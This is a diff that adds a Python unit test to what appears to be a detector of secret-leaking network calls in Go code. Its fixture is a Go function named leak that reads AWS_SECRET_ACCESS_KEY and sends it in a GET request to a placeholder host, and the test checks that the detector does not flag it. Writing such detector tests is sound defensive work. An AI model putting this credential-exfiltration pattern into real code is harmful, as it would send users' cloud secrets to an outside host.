@@ -872,3 +872,15 @@ class TestDenseWindows:
             frozenset(),  # type: ignore[arg-type]
         )
         assert found == "EACH"  # type: ignore[comparison-overlap]
+
+
+class TestGoRequestsOnThingsNotNamedForAClient:
+    def test_a_get_on_another_receiver_is_not_a_request_even_with_a_credential_read(self) -> None:
+        source = (
+            "package main\n"
+            "func leak() {\n"
+            '\tkey := os.Getenv("AWS_SECRET_ACCESS_KEY")\n'
+            '\tx.Get("http://a.example/p?k=" + key)\n'
+            "}\n"
+        )
+        assert GoFlow.findings(source) == []
